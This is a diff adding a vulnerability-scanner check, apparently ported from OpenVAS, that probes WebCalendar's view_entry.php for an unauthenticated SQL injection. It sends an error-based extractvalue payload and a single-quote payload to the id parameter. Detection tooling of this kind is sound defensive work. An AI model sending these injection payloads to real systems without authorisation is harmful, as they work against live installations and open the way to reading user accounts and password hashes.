@@ -1,0 +1,193 @@
+# WebCalendar view_entry.php 'id' SQL injection (Nov 2004)
+#
+# WebCalendar 0.9.x up to 1.0RC3 (the 1.0RC4 / 1.0.0 fix, CVS 2005-03,
+# adds `if ( empty($id) || $id <= 0 || ! is_numeric($id) )` to view_entry.php)
+# imports every GET value as a global (includes/functions.php) and
+# view_entry.php pastes $id unquoted into its first access-check query:
+#   SELECT webcal_entry.cal_id FROM webcal_entry, webcal_entry_user
+#    WHERE webcal_entry.cal_id = webcal_entry_user.cal_id
+#      AND webcal_entry.cal_id = <id> AND (webcal_entry.cal_create_by = '<login>' ...)
+# A failed query ends in includes/php-dbi.php dbi_fatal_error():
+#   <h2>Error</h2>\n<!--begin_error(dbierror)-->\n<msg>\n<!--end_error-->
+# where <msg> is "Error executing query: <mysql_error()>\n\n<br />\n<sql>" up to
+# 0.9.44, and only "Error executing query." from 0.9.45 (CVS 2004-11) to
+# 1.0RC3 (the details are commented out, later behind $phpdbiVerbose).
+# Checked against the upstream CVS history (github.com/craigk5n/webcalendar,
+# view_entry.php and includes/php-dbi.php at 0.9.44, 0.9.45 and 1.0RC4).
+# The page is reached unauthenticated when public access is enabled (otherwise
+# validate.php sends the visitor to login.php first) — same reach as the
+# source check.
+#
+# Detection (benign, read-only), per candidate directory
+# ("", /webcalendar, /WebCalendar, /calendar):
+#   1. Control: GET <dir>/view_entry.php?id=1&date=1 must answer without the
+#      WebCalendar database error page / SQL error text (also gates the probes).
+#   2. id=1 AND extractvalue(1,concat(0x7e,<a>*<b>)) — MySQL 5.1+ raises
+#      "XPATH syntax error: '~<a×b>'", which 0.9.44 and older print in the
+#      error page. The product is not in the request. No quote is used, so
+#      magic_quotes_gpc does not matter. QoD 97.
+#   3. Fallback: id=1' (the source check's request) returns the database error
+#      page ("Error executing query", the MySQL syntax error or the echoed
+#      webcal_entry query) while the control did not. Covers the 0.9.45–1.0RC3
+#      releases that hide the SQL, and older MySQL servers. QoD 75.
+#
+# Improvements over the source NASL: a database-computed proof (QoD 97), an
+# error-free control request (a page that always shows SQL error text is not
+# reported), the 0.9.45–1.0RC3 releases whose error page no longer quotes the
+# query (the NASL misses them), and the usual install directories.
+#
+# CVE mapping: the source check lists CVE-2004-1506..1510 (Joxean Koret's
+# Bugtraq advisory, BID 11651), but none of those records describes this SQL
+# injection (1506 XSS, 1507 CRLF, 1508 init.php include, 1509 path disclosure,
+# 1510 variable poisoning), and no CVE record covers it, so cves is empty.
+#
+# Ported from OpenVAS/Greenbone NVT pre2008/webcalendar_sql_injection.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.15752, GPL-2.0-only).
+uid: 8a065654-9af2-42a0-accf-d857bf6d8dcf
+name: "WebCalendar view_entry.php 'id' SQL Injection"
+description: |
+  Tests WebCalendar (0.9.x up to 1.0RC3) for the SQL injection through the id
+  parameter of view_entry.php, reachable without authentication when public
+  access is enabled. In the web root and in the /webcalendar, /WebCalendar and
+  /calendar directories, once view_entry.php answers a plain id without a
+  database error, the feed sends an id that makes MySQL raise an XPath error
+  carrying the product of two random numbers. The correct product in
+  WebCalendar's database error page confirms that the database ran the injected
+  expression; the product is not part of the request, so a page that only
+  echoes the URL is not reported. Releases that hide the SQL error details, and
+  databases without the EXTRACTVALUE function, are reported when appending a
+  single quote to id returns WebCalendar's database error page while the plain
+  request did not. The probes read no table row and change nothing.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [webcalendar, php, mysql, sqli, error-based, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://seclists.org/bugtraq/2004/Nov/132"
+  - "https://www.securityfocus.com/bid/11651"
+  - "https://github.com/craigk5n/webcalendar"
+  # OpenVAS/Greenbone NASL pre2008/webcalendar_sql_injection.nasl (GPL-2.0-only)
+
+steps:
+  # Random operands; the expected proof is computed locally.
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999) }'
+    store_as: m
+
+  - id: mint-product
+    action: script
+    code: '"" + (m.a * m.b)'
+    store_as: prod
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  # ── Loop group: every step below runs once per candidate directory ──────
+  - id: init-ctl-r
+    action: set_var
+    var_name: ctl_r
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/webcalendar", "/WebCalendar", "/calendar"]
+      var: dir
+
+  - id: init-num-r
+    action: set_var
+    var_name: num_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-quote-r
+    action: set_var
+    var_name: quote_r
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/view_entry.php?id=1&date=1"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: ctl_r
+
+  # The page must exist and show no database error for a plain id.
+  - id: gate
+    action: script
+    code: |
+      proof == "" && ctl_r.status == 200 && type_of(ctl_r.body) == "string" && stridx(ctl_r.body, "dbierror") < 0 && stridx(ctl_r.body, "Error executing query") < 0 && stridx(ctl_r.body, "error in your SQL syntax") < 0 && stridx(ctl_r.body, "XPATH syntax error") < 0
+    store_as: ok
+
+  # id=1 AND extractvalue(1,concat(0x7e,<a>*<b>)) — no quote, so
+  # magic_quotes_gpc leaves it intact.
+  - id: inject-numeric
+    action: http_request
+    method: GET
+    path: "{{dir}}/view_entry.php?id=1%20AND%20extractvalue(1,concat(0x7e,{{m.a}}*{{m.b}}))&date=1"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ok == true'
+    store_as: num_r
+
+  - id: verdict-numeric
+    action: script
+    code: |
+      if ok == true && type_of(num_r.body) == "string" && egrep("XPATH syntax error: (?:'|&#0?39;|&#x27;|&apos;)?~" + prod + "(?:[^0-9]|$)", num_r.body) != "" { "XPATH syntax error: ~" + prod } else { proof }
+    store_as: proof
+
+  - id: report-xpath
+    action: match
+    source: proof
+    pattern: "^XPATH syntax error: ~[0-9]+$"
+    on_match:
+      finding:
+        title: "WebCalendar view_entry.php 'id' SQL Injection"
+        description: "An unauthenticated GET to view_entry.php with SQL appended to the id parameter made the database compute the product of two random numbers, which came back in WebCalendar's database error page. Any query the calendar's database user may run can be injected the same way, including reading the user accounts and their password hashes."
+        remediation: "Upgrade WebCalendar to 1.0.0 or later, which rejects non-numeric entry ids in view_entry.php. As a stopgap, disable public access so that view_entry.php requires a login."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/view_entry.php with an injected id computing {{m.a}}*{{m.b}} returned the database-computed result: {{proof}}"
+      stop: true
+
+  # Fallback: the source check's single quote. WebCalendar's database error
+  # page (or the MySQL error / echoed query) while the control showed none.
+  - id: inject-quote
+    action: http_request
+    method: GET
+    path: "{{dir}}/view_entry.php?id=1%27&date=1"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ok == true && proof == ""'
+    store_as: quote_r
+
+  - id: verdict-quote
+    action: script
+    code: |
+      if proof == "" && ok == true && type_of(quote_r.body) == "string" && ((stridx(quote_r.body, "<!--begin_error(dbierror)-->") >= 0 && stridx(quote_r.body, "Error executing query") >= 0) || stridx(quote_r.body, "SELECT webcal_entry.cal_id FROM webcal_entry") >= 0 || stridx(quote_r.body, "You have an error in your SQL syntax") >= 0) { "WebCalendar database error on the entry query" } else { "" }
+    store_as: syn
+
+  - id: report-syntax
+    action: match
+    source: syn
+    pattern: "^WebCalendar database error on the entry query$"
+    on_match:
+      finding:
+        title: "WebCalendar view_entry.php 'id' SQL Injection"
+        description: "An unauthenticated GET to view_entry.php with a single quote appended to the id parameter returned WebCalendar's database error page, while the same page with a plain id showed no error: the parameter is pasted into the SQL query without validation. Any query the calendar's database user may run can be injected the same way."
+        remediation: "Upgrade WebCalendar to 1.0.0 or later, which rejects non-numeric entry ids in view_entry.php. As a stopgap, disable public access so that view_entry.php requires a login."
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "GET {{dir}}/view_entry.php?id=1'&date=1 returned WebCalendar's database error page (status {{quote_r.status}}); the same page with id=1 returned status {{ctl_r.status}} with no database error"
+      stop: true
